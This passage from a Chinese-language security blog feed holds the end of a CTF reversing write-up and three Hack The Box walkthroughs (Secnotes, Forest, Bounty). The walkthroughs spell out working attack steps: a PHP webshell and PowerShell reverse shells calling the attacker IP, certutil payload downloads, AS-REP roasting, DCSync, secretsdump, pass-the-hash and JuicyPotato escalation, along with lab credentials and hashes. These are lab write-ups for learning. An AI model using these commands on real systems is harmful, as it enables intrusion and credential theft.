+&lt;img src=&quot;image-3.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;找到對應的 string resource 再替換一下就拿到完整的 flag
+&lt;img src=&quot;image-4.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;flag-decoder&lt;/h2&gt;
+&lt;p&gt;這題是一個用 upx 加殼（壓縮）的 ELF 檔案，但我有做些修改沒辦法直接脫殼&lt;/p&gt;
+&lt;p&gt;第一步就是先脫殼&lt;br /&gt;
+upx 的特徵蠻明顯的，還有一些 IDA 的基本操作這邊就不再贅述
+&lt;img src=&quot;image-5.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;大概就是 IDA 跳警告之後 eip 會出現 main() 的形狀&lt;br /&gt;
+這裡代表已經載入原始的檔案了&lt;br /&gt;
+&lt;img src=&quot;image-6.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;接下來把原始的 binary dump 出來&lt;br /&gt;
+&lt;img src=&quot;image-7.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;看起來執行結果跟加殼後一樣&lt;br /&gt;
+脫殼成功後再次用 IDA 分析找到 &lt;code&gt;main()&lt;/code&gt;
+&lt;img src=&quot;image-8.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;這邊有 anti-debug 不過直接跳過判斷就好&lt;br /&gt;
+&lt;img src=&quot;image-9.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;關鍵是在 &lt;code&gt;sub_401775()&lt;/code&gt; 會對 flag 做解密&lt;br /&gt;
+可以在解密後從 stack 的殘留值取得 flag&lt;br /&gt;
+&lt;img src=&quot;image-10.png&quot; alt=&quot;img&quot; /&gt;
+&lt;img src=&quot;image-11.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;再把這裡 dump 下來
+&lt;img src=&quot;image-12.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;會拿到一串 0 跟 1，再到提示給的&lt;a href=&quot;https://bahamas10.github.io/binary-to-qrcode/&quot;&gt;網站&lt;/a&gt;
+拿到 QR code 掃描一下就拿到 flag 了。
+&lt;img src=&quot;image-13.png&quot; alt=&quot;alt text&quot; /&gt;&lt;/p&gt;
+</content:encoded></item><item><title>[HTB] Secnotes Walkthrough</title><link>https://flydragonw.github.io/posts/htb_secnotes/</link><guid isPermaLink="true">https://flydragonw.github.io/posts/htb_secnotes/</guid><description>Secnotes Write-up w/o Metasploit</description><pubDate>Thu, 25 Apr 2024 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;&lt;img src=&quot;https://visitor-badge.laobi.icu/badge?page_id=flydragon.blog.htb_secnotes&amp;amp;left_color=%232b3645&amp;amp;right_color=%2364a2e8&quot; alt=&quot;visitor badge&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;前言&lt;/h2&gt;
+&lt;p&gt;這台是 Hack The Box 的 Secnotes，難度是 Medium&lt;/p&gt;
+&lt;p&gt;使用到的技巧：&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;SQL injection&lt;/li&gt;
+&lt;li&gt;Windows php revshell&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;Attacker: &lt;code&gt;10.10.16.3&lt;/code&gt;&lt;br /&gt;
+Target: &lt;code&gt;10.10.10.97&lt;/code&gt;&lt;/p&gt;
+&lt;h2&gt;Recon&lt;/h2&gt;
+&lt;ol&gt;
+&lt;li&gt;nmap&lt;/li&gt;
+&lt;/ol&gt;
+&lt;pre&gt;&lt;code&gt;sudo nmap -sV -sC 10.10.10.97
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;PORT     STATE SERVICE      REASON          VERSION
+80/tcp   open  http         syn-ack ttl 127 Microsoft IIS httpd 10.0
+|_http-server-header: Microsoft-IIS/10.0
+| http-methods: 
+|   Supported Methods: OPTIONS TRACE GET HEAD POST
+|_  Potentially risky methods: TRACE
+| http-title: Secure Notes - Login
+|_Requested resource was login.php
+445/tcp  open  microsoft-ds syn-ack ttl 127 Microsoft Windows 7 - 10 microsoft-ds (workgroup: HTB)
+8808/tcp open  http         syn-ack ttl 127 Microsoft IIS httpd 10.0
+|_http-server-header: Microsoft-IIS/10.0
+| http-methods: 
+|   Supported Methods: OPTIONS TRACE GET HEAD POST
+|_  Potentially risky methods: TRACE
+|_http-title: IIS Windows
+Service Info: Host: SECNOTES; OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+| smb2-time: 
+|   date: 2024-04-25T01:48:40
+|_  start_date: N/A
+| smb2-security-mode: 
+|   3.1.1: 
+|_    Message signing enabled but not required
+|_clock-skew: mean: -4m21s, deviation: 0s, median: -4m21s
+| smb-security-mode: 
+|   authentication_level: user
+|   challenge_response: supported
+|_  message_signing: disabled (dangerous, but default)
+| p2p-conficker: 
+|   Checking for Conficker.C or higher...
+|   Check 1 (port 25086/tcp): CLEAN (Timeout)
+|   Check 2 (port 11121/tcp): CLEAN (Timeout)
+|   Check 3 (port 53444/udp): CLEAN (Timeout)
+|   Check 4 (port 11511/udp): CLEAN (Timeout)
+|_  0/4 checks are positive: Host is CLEAN or ports are blocked
+&lt;/code&gt;&lt;/pre&gt;
+&lt;ol&gt;
+&lt;li&gt;80 port&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;先看一下 Web，是個可以寫筆記的網頁，需要註冊帳號，塞一個簡單的 XSS payload
+&lt;img src=&quot;1.png&quot; alt=&quot;img&quot; /&gt;
+可以收到自己的 cookie
+&lt;img src=&quot;2.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;在 Contact Us 功能送一樣的 payload 沒收到東西&lt;br /&gt;
+只知道有個 &lt;code&gt;tyler@secnotes.htb&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;路徑也沒掃到什麼，回來玩其他功能&lt;br /&gt;
+註冊帳號時填入 SQLi payload 可以拿到一組 credential&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;\\secnotes.htb\new-site
+tyler / 92g!mA8BGjOirkL%OG*&amp;amp;
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;&lt;img src=&quot;3.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;Exploit&lt;/h2&gt;
+&lt;p&gt;登入 tyler 的帳號&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;smbclient -N \\\\10.10.10.97\\new-site -U &quot;tyler%92g\!mA8BGjOirkL%OG*&amp;amp;&quot;
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;這個 new-site 在 8808 port 上&lt;br /&gt;
+接下來上傳 nc.exe 跟 php webshell&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;&amp;lt;?php
+system(&quot;nc.exe -e cmd.exe 10.10.16.3 4444&quot;);
+?&amp;gt;
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;收到 user shell
+&lt;img src=&quot;4.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;Privilege Escalation&lt;/h2&gt;
+&lt;p&gt;這個 user 權限有點低，連 systeminfo 都不能用，要另外尋找提權路線&lt;/p&gt;
+&lt;p&gt;tyler 的桌面上有個 bash.lnk 把它印出來可以看到一個 bash.exe 的路徑&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;C:\Windows\System32\bash.exe
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;結果沒辦法執行，過去看發現根本沒這個檔案 ==&lt;br /&gt;
+用 where.exe 找才知道正確的路徑，有點通靈了&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;where.exe /R C:\ bash.exe
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;C:\Windows\WinSxS\amd64_microsoft-windows-lxss-bash_31bf3856ad364e35_10.0.17134.1_none_251beae725bc7de5\bash.exe
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;執行之後會拿到一個 linux 的 root shell&lt;br /&gt;
+ls 會看到 smbserver 上的檔案，root 家目錄有個 filesystem&lt;br /&gt;
+推測應該是做了什麼操作讓 linux 跟 smbserver 共用目錄&lt;br /&gt;
+用 history 就可以看到&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;8  mkdir filesystem
+9  mount //127.0.0.1/c$ filesystem/
+10  sudo apt install cifs-utils
+11  mount //127.0.0.1/c$ filesystem/
+12  mount //127.0.0.1/c$ filesystem/ -o user=administrator
+13  cat /proc/filesystems
+14  sudo modprobe cifs
+15  smbclient
+16  apt install smbclient
+17  smbclient
+18  smbclient -U &apos;administrator%u6!4ZwgwOM#^OBf#Nwnh&apos; \\\\127.0.0.1\\c$
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;可以看到一組 admin 的 credential&lt;br /&gt;
+沒意外的話 psexec 可以拿 root shell&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;impacket-psexec administrator:&apos;u6!4ZwgwOM#^OBf#Nwnh&apos;@10.10.10.97
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;拿到 root shell
+&lt;img src=&quot;6.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+</content:encoded></item><item><title>[HTB] Forest Walkthrough</title><link>https://flydragonw.github.io/posts/htb_forest/</link><guid isPermaLink="true">https://flydragonw.github.io/posts/htb_forest/</guid><description>Forest Write-up w/o Metasploit</description><pubDate>Wed, 24 Apr 2024 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;&lt;img src=&quot;https://visitor-badge.laobi.icu/badge?page_id=flydragon.blog.htb_forest&amp;amp;left_color=%232b3645&amp;amp;right_color=%2364a2e8&quot; alt=&quot;visitor badge&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;前言&lt;/h2&gt;
+&lt;p&gt;這台是 Hack The Box 的 Forest，難度是 Easy，也是 AD 101 的第一台&lt;/p&gt;
+&lt;p&gt;使用到的技巧：&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;ldapsearch&lt;/li&gt;
+&lt;li&gt;john crack hash&lt;/li&gt;
+&lt;li&gt;SharpHound + BloodHound CE&lt;/li&gt;
+&lt;li&gt;DCSync&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;Attacker: &lt;code&gt;10.10.16.3&lt;/code&gt;&lt;br /&gt;
+Target: &lt;code&gt;10.10.10.161&lt;/code&gt;&lt;/p&gt;
+&lt;h2&gt;Recon&lt;/h2&gt;
+&lt;ol&gt;
+&lt;li&gt;nmap&lt;/li&gt;
+&lt;/ol&gt;
+&lt;pre&gt;&lt;code&gt;sudo nmap -sV -sC 10.10.10.161
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;PORT      STATE SERVICE      REASON          VERSION
+88/tcp    open  kerberos-sec syn-ack ttl 127 Microsoft Windows Kerberos (server time: 2024-04-22 05:29:52Z)
+135/tcp   open  msrpc        syn-ack ttl 127 Microsoft Windows RPC
+139/tcp   open  netbios-ssn  syn-ack ttl 127 Microsoft Windows netbios-ssn
+389/tcp   open  ldap         syn-ack ttl 127 Microsoft Windows Active Directory LDAP (Domain: htb.local, Site: Default-First-Site-Name)
+445/tcp   open  microsoft-ds syn-ack ttl 127 Windows Server 2016 Standard 14393 microsoft-ds (workgroup: HTB)
+464/tcp   open  kpasswd5?    syn-ack ttl 127
+593/tcp   open  ncacn_http   syn-ack ttl 127 Microsoft Windows RPC over HTTP 1.0
+636/tcp   open  tcpwrapped   syn-ack ttl 127
+3268/tcp  open  ldap         syn-ack ttl 127 Microsoft Windows Active Directory LDAP (Domain: htb.local, Site: Default-First-Site-Name)
+3269/tcp  open  tcpwrapped   syn-ack ttl 127
+5985/tcp  open  http         syn-ack ttl 127 Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-title: Not Found
+|_http-server-header: Microsoft-HTTPAPI/2.0
+9389/tcp  open  mc-nmf       syn-ack ttl 127 .NET Message Framing
+47001/tcp open  http         syn-ack ttl 127 Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-server-header: Microsoft-HTTPAPI/2.0
+|_http-title: Not Found
+49664/tcp open  msrpc        syn-ack ttl 127 Microsoft Windows RPC
+49665/tcp open  msrpc        syn-ack ttl 127 Microsoft Windows RPC
+49666/tcp open  msrpc        syn-ack ttl 127 Microsoft Windows RPC
+49667/tcp open  msrpc        syn-ack ttl 127 Microsoft Windows RPC
+49671/tcp open  msrpc        syn-ack ttl 127 Microsoft Windows RPC
+49678/tcp open  ncacn_http   syn-ack ttl 127 Microsoft Windows RPC over HTTP 1.0
+49679/tcp open  msrpc        syn-ack ttl 127 Microsoft Windows RPC
+49684/tcp open  msrpc        syn-ack ttl 127 Microsoft Windows RPC
+49707/tcp open  msrpc        syn-ack ttl 127 Microsoft Windows RPC
+49983/tcp open  msrpc        syn-ack ttl 127 Microsoft Windows RPC
+Service Info: Host: FOREST; OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+| p2p-conficker: 
+|   Checking for Conficker.C or higher...
+|   Check 1 (port 5597/tcp): CLEAN (Couldn&apos;t connect)
+|   Check 2 (port 32753/tcp): CLEAN (Couldn&apos;t connect)
+|   Check 3 (port 51508/udp): CLEAN (Timeout)
+|   Check 4 (port 44587/udp): CLEAN (Failed to receive data)
+|_  0/4 checks are positive: Host is CLEAN or ports are blocked
+| smb-os-discovery: 
+|   OS: Windows Server 2016 Standard 14393 (Windows Server 2016 Standard 6.3)
+|   Computer name: FOREST
+|   NetBIOS computer name: FOREST\x00
+|   Domain name: htb.local
+|   Forest name: htb.local
+|   FQDN: FOREST.htb.local
+|_  System time: 2024-04-21T22:30:47-07:00
+| smb2-time: 
+|   date: 2024-04-22T05:30:48
+|_  start_date: 2024-04-22T05:05:05
+| smb2-security-mode: 
+|   3.1.1: 
+|_    Message signing enabled and required
+| smb-security-mode: 
+|   account_used: &amp;lt;blank&amp;gt;
+|   authentication_level: user
+|   challenge_response: supported
+|_  message_signing: required
+|_clock-skew: mean: 2h22m36s, deviation: 4h02m30s, median: 2m35s
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;可以知道這台是 htb.local 的 Domain Controller&lt;br /&gt;
+5985 port 也是開的，推測 WinRM 是打開的&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;ldapsearch&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;3268 port 開了 ldap 用 ldapsearch 輔助&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;ldapsearch -H ldap://10.10.10.161 -x -s base namingcontexts
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;&lt;code&gt;-x&lt;/code&gt; Simple authentication&lt;br /&gt;
+&lt;code&gt;-s&lt;/code&gt; Scope&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;namingContexts: DC=htb,DC=local
+namingContexts: CN=Configuration,DC=htb,DC=local
+namingContexts: CN=Schema,CN=Configuration,DC=htb,DC=local
+namingContexts: DC=DomainDnsZones,DC=htb,DC=local
+namingContexts: DC=ForestDnsZones,DC=htb,DC=local
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;接下來用 GetNPUsers&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;impacket-GetNPUsers htb.local/ -dc-ip 10.10.10.161 -request
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;可以拿到 &lt;code&gt;svc-alfresco&lt;/code&gt; 這個 user 的 password hash&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;$krb5asrep$23$svc-alfresco@HTB.LOCAL:c5415db6bb764e14a48fb634733aa7e7$c0608bb5a59e8c04a8ab26f187fb054e7be2c2c3ba0c533fb757079b471f5a3be620715925c4b6d914b9fe8e65762e4401b2a45b9d88038f78e63a9e5913c99d803737071d073c0c8085b682e6384c6ae7328e8188cb6d2c462b4b0ccc9fb59a260a901c2bd0651436604359f01ca60806567b4923f9df22ed2f2678d200b609f20ea89a1f0f3ec2e7f89c67a5df6e2a6ed55654bd91505b81ad9eb87ed999a8bf29003ed24eeae0b99e4f8d25763bf2031c2d643375a65cd5d9ee4f276bd96bc7e1da3397a366e2ec58f01a7f700a944784939094fae05d2395e4c7838a015afcd39b77c5fe
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;接下來用 john + rockyou.txt&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;john hash.txt --wordlist=/usr/share/wordlists/rockyou.txt
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;s3rvice          ($krb5asrep$23$svc-alfresco@HTB.LOCAL)
+&lt;/code&gt;&lt;/pre&gt;
+&lt;h2&gt;Exploit&lt;/h2&gt;
+&lt;p&gt;用取得的 credential 嘗試登入&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;evil-winrm -i 10.10.10.161 -u svc-alfresco -p s3rvice
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;成功取得 User Shell&lt;br /&gt;
+&lt;img src=&quot;1.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;Privilege Escalation&lt;/h2&gt;
+&lt;p&gt;用 bloodhound 繼續 recon&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;bloodhound-python -d htb.local -u svc-alfresco -p s3rvice -gc forest.htb.local -c all -ns 10.10.10.161
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;報錯ㄌ，乖乖到 target 上執行，在那之前先開 neo4j 跟 bloodhound&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;sudo neo4j console
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;bloodhound
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;接下來上傳 &lt;code&gt;SharpHound.exe&lt;/code&gt;&lt;br /&gt;
+https://github.com/BloodHoundAD/SharpHound/releases/tag/v2.3.3&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;certutil.exe -urlcache -split -f http://10.10.16.3:8000/SharpHound.exe
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;執行 SharpHound&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;.\SharpHound.exe -c all
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;會拿到一個 zip 檔&lt;br /&gt;
+&lt;img src=&quot;2.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;Evil-WinRM 還是挺好用的，可以直接下 download 傳回攻擊機，不用架 smbserver 傳輸&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;download 20240423174653_BloodHound.zip
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;把 zip 檔上傳到 BloodHound&lt;/p&gt;
+&lt;p&gt;&lt;em&gt;Note: 無法上傳可能是版本問題，建議都用最新版的 BloodHound 跟 SharpHound&lt;/em&gt;&lt;br /&gt;
+最新版 BloodHound 使用方法&lt;br /&gt;
+(登入時 docker exited 可能是你的 RAM 不夠)&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;wget https://ghst.ly/getbhce -O docker-compose.yml
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;docker-compose up -d
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;在 cypher 搜 domain admin 設成 end node，會列出 path 特別牛
+&lt;img src=&quot;3.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;但我不知道 CanPSRemote 怎麼利用 QQ&lt;br /&gt;
+照著 BloodHound 的提示做會報錯&lt;/p&gt;
+&lt;p&gt;所以把 CanPSRemote 拔掉，再搜尋一次&lt;br /&gt;
+&lt;img src=&quot;4.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;WriteDACL 可以做 DCSync 攻擊，這樣路線就蠻明確了&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;創建一個 user 並加入 EXCHANGE WINDOWS PERMISSIONS group&lt;/li&gt;
+&lt;li&gt;DCsync 攻擊 dump 出 password&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;創建 user&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;net user flydragon password123 /add /domain
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;把剛剛創建的 user 加進 EXCHANGE WINDOWS PERMISSIONS group&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;net group &quot;EXCHANGE WINDOWS PERMISSIONS&quot; /add flydragon
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;接下來照著 BloodHound 給的建議做&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;$SecPassword = ConvertTo-SecureString &apos;password123&apos; -AsPlainText -Force
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;$Cred = New-Object System.Management.Automation.PSCredential(&apos;htb\flydragon&apos;, $SecPassword)
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;Add-DomainObjectAcl -Credential $Cred -TargetIdentity &quot;DC=htb,DC=local&quot; -PrincipalIdentity flydragon -Rights DCSync
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;最後一行報錯了，查了一下知道要 import PowerView module&lt;br /&gt;
+(kali 上已經有了 &lt;code&gt;/usr/share/windows-resources/powersploit/Recon/PowerView.ps1&lt;/code&gt;)&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;certutil.exe -urlcache -split -f http://10.10.16.3:8000/PowerView.ps1
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;Import-Module .\PowerView.ps1
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;再送一次這個&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;Add-DomainObjectAcl -Credential $Cred -TargetIdentity &quot;DC=htb,DC=local&quot; -PrincipalIdentity flydragon -Rights DCSync
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;可以開始 dump password ㄌ！&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;impacket-secretsdump htb.local/flydragon:password123@10.10.10.161
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;會有很多個，但重點是 Administrator 的密碼&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;htblocal\Administrator:500:aad3b435b51404eeaad3b435b51404ee:32693b11e6aa90eb43d32c72a07ceea6:::
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;impacket-psexec htb.local/Administrator@10.10.10.161 -hashes aad3b435b51404eeaad3b435b51404ee:32693b11e6aa90eb43d32c72a07ceea6
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;拿到 Root Shell
+&lt;img src=&quot;5.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;後記&lt;/h2&gt;
+&lt;p&gt;這台我分兩天才打完，確定是 Easy 嗎 Orz&lt;/p&gt;
+</content:encoded></item><item><title>[HTB] Bounty Walkthrough</title><link>https://flydragonw.github.io/posts/htb_bounty/</link><guid isPermaLink="true">https://flydragonw.github.io/posts/htb_bounty/</guid><description>Bounty Write-up w/o Metasploit</description><pubDate>Mon, 15 Apr 2024 00:00:00 GMT</pubDate><content:encoded>&lt;p&gt;&lt;img src=&quot;https://visitor-badge.laobi.icu/badge?page_id=flydragon.blog.htb_bounty&amp;amp;left_color=%232b3645&amp;amp;right_color=%2364a2e8&quot; alt=&quot;visitor badge&quot; /&gt;&lt;/p&gt;
+&lt;h2&gt;前言&lt;/h2&gt;
+&lt;p&gt;這台是 Hack The Box 的 Bounty，難度是 Easy&lt;/p&gt;
+&lt;p&gt;使用到的技巧：&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;更多彈 rev-shell 的方法&lt;/li&gt;
+&lt;li&gt;JuicyPotato 提權&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;Attacker: &lt;code&gt;10.10.16.2&lt;/code&gt;&lt;br /&gt;
+Target: &lt;code&gt;10.10.10.93&lt;/code&gt;&lt;/p&gt;
+&lt;h2&gt;Recon&lt;/h2&gt;
+&lt;ol&gt;
+&lt;li&gt;nmap&lt;/li&gt;
+&lt;/ol&gt;
+&lt;pre&gt;&lt;code&gt;sudo nmap -sV -sC 10.10.10.93
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;PORT   STATE SERVICE VERSION
+80/tcp open  http    Microsoft IIS httpd 7.5
+|_http-server-header: Microsoft-IIS/7.5
+|_http-title: Bounty
+| http-methods: 
+|_  Potentially risky methods: TRACE
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;開了 80 port，是一張圖片&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;dirsearch&lt;/li&gt;
+&lt;/ol&gt;
+&lt;pre&gt;&lt;code&gt;dirsearch -u http://10.10.10.93/ -r
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;沒搜到什麼&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;gobuster&lt;br /&gt;
+沒其他想法所以換個目錄列舉的工具跟字典檔&lt;/li&gt;
+&lt;/ol&gt;
+&lt;pre&gt;&lt;code&gt;gobuster dir -u 10.10.10.93 -w /usr/share/wordlists/dirbuster/directory-list-lowercase-2.3-medium.txt -t 20
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;只搜到一個 &lt;code&gt;/uploadedfiles&lt;/code&gt; (Forbidden)&lt;br /&gt;
+這邊卡住了，看別人的 write-up 才知道還有一個 &lt;code&gt;transfer.aspx&lt;/code&gt; ==&lt;br /&gt;
+可以用來上傳檔案&lt;/p&gt;
+&lt;h2&gt;Exploit&lt;/h2&gt;
+&lt;p&gt;上傳功能不能傳 &lt;code&gt;.aspx&lt;/code&gt; 改用 &lt;code&gt;web.config&lt;/code&gt; 是類似 &lt;code&gt;.htaccess&lt;/code&gt; 的東東&lt;br /&gt;
+https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Upload%20Insecure%20Files/Configuration%20IIS%20web.config/web.config&lt;/p&gt;
+&lt;p&gt;傳上去就有 webshell 了&lt;br /&gt;
+&lt;img src=&quot;1.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;接下來嘗試彈 rev-shell&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;nc.exe -e cmd.exe 10.10.16.2 4444
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;沒收到 shell 換個 payload&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;powershell -NoP -NonI -W Hidden -Exec Bypass -Command New-Object System.Net.Sockets.TCPClient(&quot;10.10.16.2&quot;,4444);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2&amp;gt;&amp;amp;1 | Out-String );$sendback2  = $sendback + &quot;PS &quot; + (pwd).Path + &quot;&amp;gt; &quot;;$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;還是沒收到，再換一個&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;powershell -nop -c &quot;$client = New-Object System.Net.Sockets.TCPClient(&apos;10.10.16.2&apos;,4444);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2&amp;gt;&amp;amp;1 | Out-String );$sendback2 = $sendback + &apos;PS &apos; + (pwd).Path + &apos;&amp;gt; &apos;;$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()&quot;
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;收到 uesr shell&lt;/p&gt;
+&lt;h2&gt;Privilege Escalation&lt;/h2&gt;
+&lt;p&gt;看評論的時候被暴雷了，知道可以直接用 Potato 一刀殺進去&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;whoami /priv
+&lt;/code&gt;&lt;/pre&gt;
+&lt;pre&gt;&lt;code&gt;Privilege Name                Description                               State   
+============================= ========================================= ========
+SeAssignPrimaryTokenPrivilege Replace a process level token             Disabled
+SeIncreaseQuotaPrivilege      Adjust memory quotas for a process        Disabled
+SeAuditPrivilege              Generate security audits                  Disabled
+SeChangeNotifyPrivilege       Bypass traverse checking                  Enabled 
+SeImpersonatePrivilege        Impersonate a client after authentication Enabled 
+SeIncreaseWorkingSetPrivilege Increase a process working set            Disabled
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;其中 &lt;code&gt;SeImpersonatePrivilege&lt;/code&gt; 是 Enabled 代表可以用 Potato 提權&lt;br /&gt;
+上傳 jucypotato 和 reverse-shell.bat 就完成準備工作了&lt;/p&gt;
+&lt;pre&gt;&lt;code&gt;.\JuicyPotato.exe -t * -p reverse-shell.bat -l 4444
+&lt;/code&gt;&lt;/pre&gt;
+&lt;p&gt;&lt;img src=&quot;3.png&quot; alt=&quot;img&quot; /&gt;&lt;/p&gt;
+&lt;p&gt;收到 system shell&lt;/p&gt;
